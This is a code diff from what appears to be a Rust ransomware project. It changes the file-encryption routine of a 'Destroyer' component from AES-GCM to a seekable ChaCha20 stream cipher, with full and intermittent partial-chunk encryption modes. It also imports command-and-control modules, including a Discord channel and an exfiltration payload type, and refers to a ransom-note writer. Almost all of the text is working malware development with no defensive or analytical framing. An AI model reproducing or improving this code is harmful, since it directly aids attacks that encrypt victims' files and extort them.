@@ -7,10 +7,9 @@ use crate::C2::Channel;
 use crate::C2::c2_manager::ExfilPayload;
 use crate::C2::discord::DiscordChannel;
 use crate::C2::fallback::{self, Fallback};
-
-use aes_gcm::{
-    Aes256Gcm, Nonce,
-    aead::{Aead, KeyInit},
+use chacha20::{
+    cipher::{KeyIvInit, StreamCipher, StreamCipherSeek},
+    ChaCha20,
 };
 use rand::RngExt;
 use sha2::{Digest, Sha256};
@@ -188,73 +187,70 @@ impl Destroyer {
             let _ = std::fs::remove_file(&new_path);
         }
         let _ = std::fs::rename(&file, &new_path);
-
         self.counter.increment(file_size);
     }
 
-    fn apply_encryption(
-        file: &Path,
-        key: &[u8; 32],
-        nonce: &[u8; 12],
-        file_size: u64,
-        mode: &EncryptionMode,
-    ) -> Result<(), std::io::Error> {
-        use std::fs::OpenOptions;
-        let mut f = OpenOptions::new().read(true).write(true).open(file)?;
+fn apply_encryption(
+    file: &Path,
+    key: &[u8; 32],
+    nonce: &[u8; 12],
+    file_size: u64,
+    mode: &EncryptionMode,
+) -> Result<(), std::io::Error> {
+    use std::fs::OpenOptions;
+    let mut f = OpenOptions::new().read(true).write(true).open(file)?;
 
-        let chunks: Vec<(u64, usize)> = match mode {
-            EncryptionMode::Full => vec![(0, file_size as usize)],
-            EncryptionMode::PartialSmallChunks => {
-                let cs = 32 * 1024u64;
-                vec![
-                    (0, cs.min(file_size) as usize),
-                    (
-                        (file_size / 4).min(file_size.saturating_sub(cs)),
-                        cs.min(file_size) as usize,
-                    ),
-                    (
-                        (file_size / 2).min(file_size.saturating_sub(cs)),
-                        cs.min(file_size) as usize,
-                    ),
-                ]
+    let chunks: Vec<(u64, usize)> = match mode {
+        EncryptionMode::Full => vec![(0, file_size as usize)],
+        EncryptionMode::PartialSmallChunks => {
+            let cs = 32 * 1024u64;
+            vec![
+                (0, cs.min(file_size) as usize),
+                (
+                    (file_size / 4).min(file_size.saturating_sub(cs)),
+                    cs.min(file_size) as usize,
+                ),
+                (
+                    (file_size / 2).min(file_size.saturating_sub(cs)),
+                    cs.min(file_size) as usize,
+                ),
+            ]
+        }
+        EncryptionMode::PartialLargeChunks => {
+            let cs = 64 * 1024u64;
+            let mut v = Vec::with_capacity(5);
+            for pct in [0u64, 20, 40, 60, 80] {
+                let off = (file_size * pct / 100).min(file_size.saturating_sub(cs));
+                v.push((off, cs.min(file_size) as usize));
             }
-            EncryptionMode::PartialLargeChunks => {
-                let cs = 64 * 1024u64;
-                let mut v = Vec::with_capacity(5);
-                for pct in [0u64, 20, 40, 60, 80] {
-                    let off = (file_size * pct / 100).min(file_size.saturating_sub(cs));
-                    v.push((off, cs.min(file_size) as usize));
-                }
-                v
-            }
-        };
+            v
+        }
+    };
 
-        let cipher = Aes256Gcm::new(key.into());
-        let gcm_nonce = Nonce::from_slice(nonce);
-        let mut buffer = vec![0u8; 64 * 1024];
+    let mut cipher = ChaCha20::new(key.into(), nonce.into());
+    let mut buffer = vec![0u8; 64 * 1024];
 
-        for (offset, len) in chunks {
-            if len == 0 || offset >= file_size {
-                continue;
-            }
-            let len = len.min((file_size - offset) as usize);
-            if len == 0 {
-                continue;
-            }
-
-            f.seek(SeekFrom::Start(offset))?;
-            f.read_exact(&mut buffer[..len])?;
-
-            let ct = cipher
-                .encrypt(gcm_nonce, buffer[..len].as_ref())
-                .map_err(|_| std::io::Error::new(std::io::ErrorKind::Other, "AES-GCM failed"))?;
-
-            f.seek(SeekFrom::Start(offset))?;
-            f.write_all(&ct)?;
+    for (offset, len) in chunks {
+        if len == 0 || offset >= file_size {
+            continue;
+        }
+        let len = len.min((file_size - offset) as usize);
+        if len == 0 {
+            continue;
         }
 
-        Ok(())
+        f.seek(SeekFrom::Start(offset))?;
+        f.read_exact(&mut buffer[..len])?;
+
+        cipher.seek(offset);
+        cipher.apply_keystream(&mut buffer[..len]);
+
+        f.seek(SeekFrom::Start(offset))?;
+        f.write_all(&buffer[..len])?;
     }
+
+    Ok(())
+}
 
     fn ransomeware_message_writer(&self) {
         let desktop = match dirs::desktop_dir() {
